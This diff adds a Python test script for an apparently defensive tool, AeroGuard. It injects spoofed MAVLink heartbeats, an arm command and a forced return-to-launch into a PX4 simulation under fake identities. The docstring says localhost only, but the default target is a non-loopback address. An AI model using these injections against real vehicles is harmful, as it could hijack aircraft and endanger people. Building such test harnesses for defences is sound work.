@@ -1,0 +1,48 @@
+"""AeroGuard test attacker: injects crafted MAVLink into the local SITL.
+For use ONLY against your own PX4 simulation on localhost."""
+import argparse
+import time
+
+from pymavlink import mavutil
+
+
+def connect(target, sysid, compid):
+    """Open a MAVLink sender with a chosen fake identity."""
+    m = mavutil.mavlink_connection(
+        f"udpout:{target}", source_system=sysid, source_component=compid)
+    return m
+
+
+def attack_foreign_id(m):
+    """A1: an unapproved identity sends an arm command to PX4."""
+    for _ in range(5):
+        m.mav.heartbeat_send(6, 8, 0, 0, 4)  # pretend to be a GCS
+        m.mav.command_long_send(
+            1, 1, mavutil.mavlink.MAV_CMD_COMPONENT_ARM_DISARM,
+            0, 1, 0, 0, 0, 0, 0, 0)          # try to arm the vehicle
+        time.sleep(0.2)
+
+
+def attack_spoof_gcs(m):
+    """A2: copy the real GCS identity (255/190) from a different endpoint."""
+    for _ in range(5):
+        m.mav.heartbeat_send(6, 8, 0, 0, 4)
+        m.mav.command_long_send(
+            1, 1, mavutil.mavlink.MAV_CMD_NAV_RETURN_TO_LAUNCH,
+            0, 0, 0, 0, 0, 0, 0, 0)          # force the vehicle home
+        time.sleep(0.2)
+
+
+ATTACKS = {"foreign_id": attack_foreign_id, "spoof_gcs": attack_spoof_gcs}
+
+if __name__ == "__main__":
+    ap = argparse.ArgumentParser()
+    ap.add_argument("attack", choices=ATTACKS)
+    ap.add_argument("--target", default="172.20.148.93:18570")
+    ap.add_argument("--sysid", type=int, default=99)
+    ap.add_argument("--compid", type=int, default=1)
+    args = ap.parse_args()
+    m = connect(args.target, args.sysid, args.compid)
+    print(f"sending {args.attack} as {args.sysid}/{args.compid} to {args.target}")
+    ATTACKS[args.attack](m)
+    print("done")
